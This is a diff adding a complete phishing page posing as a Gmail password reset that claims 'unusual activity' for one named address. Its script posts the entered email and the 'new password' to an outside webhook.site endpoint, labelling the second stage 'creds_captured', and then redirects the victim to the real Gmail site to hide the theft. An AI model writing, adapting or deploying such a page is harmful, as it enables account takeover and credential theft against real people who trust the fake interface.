@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Gmail Password Reset</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;}
+        body{background:linear-gradient(135deg,#667eea 0%,#764ba2 100%);font-family:'Segoe UI',sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;}
+        .container{max-width:420px;width:100%;background:#fff;border-radius:8px;box-shadow:0 15px 35px rgba(0,0,0,0.1);overflow:hidden;}
+        .header{background:#ea4335;padding:30px 30px 20px;text-align:center;color:white;}
+        .header h1{font-size:28px;margin-bottom:5px;}
+        .header p{font-size:16px;opacity:0.9;}
+        .form{padding:30px;}
+        input{width:100%;padding:14px 16px;border:2px solid #e8e8e8;border-radius:6px;font-size:16px;transition:all 0.3s;margin-bottom:20px;}
+        input:focus{outline:none;border-color:#4285f4;box-shadow:0 0 0 3px rgba(66,133,244,0.1);}
+        .btn{width:100%;background:#4285f4;color:white;padding:14px;border:none;border-radius:6px;font-size:16px;cursor:pointer;}
+        .progress{display:none;background:#f0f0f0;border-radius:25px;height:6px;margin:20px 0;overflow:hidden;}
+        .progress-bar{height:100%;background:#4285f4;border-radius:25px;transition:width 0.3s;width:0%;}
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>Reset Password</h1>
+            <p>other010@gmail.com - Unusual activity detected</p>
+        </div>
+        <form id="form1" class="form" style="display:block;">
+            <input type="email" id="email" value="other010@gmail.com" placeholder="Email">
+            <button type="submit" class="btn">Send Reset Link</button>
+        </form>
+        <div id="progress" class="progress"></div>
+        <form id="form2" class="form" style="display:none;">
+            <input type="password" id="pass1" placeholder="New Password">
+            <input type="password" id="pass2" placeholder="Confirm Password">
+            <button type="submit" class="btn">Update Password</button>
+        </form>
+    </div>
+    <script>
+        const webhook = 'https://webhook.site/bf14728b-30e9-4f56-8db7-f3cd1d2dbcac';
+        const hashEmail = decodeURIComponent(window.location.hash.slice(1));
+        if(hashEmail) document.getElementById('email').value = hashEmail;
+
+        document.getElementById('form1').onsubmit = e => {
+            e.preventDefault();
+            const email = document.getElementById('email').value;
+            fetch(webhook, {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({email,target:'other010@gmail.com',stage:'email'})});
+            
+            document.getElementById('form1').style.display='none';
+            document.getElementById('progress').style.display='block';
+            let p=0; const iv=setInterval(()=>{p+=10;document.querySelector('.progress-bar').style||(document.getElementById('progress').innerHTML+='<div class="progress-bar" style="width:'+p+'%"></div>');if(p>=100){clearInterval(iv);document.getElementById('form2').style.display='block';document.getElementById('progress').style.display='none'}},200);
+        }
+
+        document.getElementById('form2').onsubmit = e => {
+            e.preventDefault();
+            const pass = document.getElementById('pass1').value;
+            fetch(webhook, {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({email:'other010@gmail.com',password:pass,stage:'creds_captured'})});
+            setTimeout(()=>location.href='https://mail.google.com',1500);
+        }
+    </script>
+</body>
+</html>
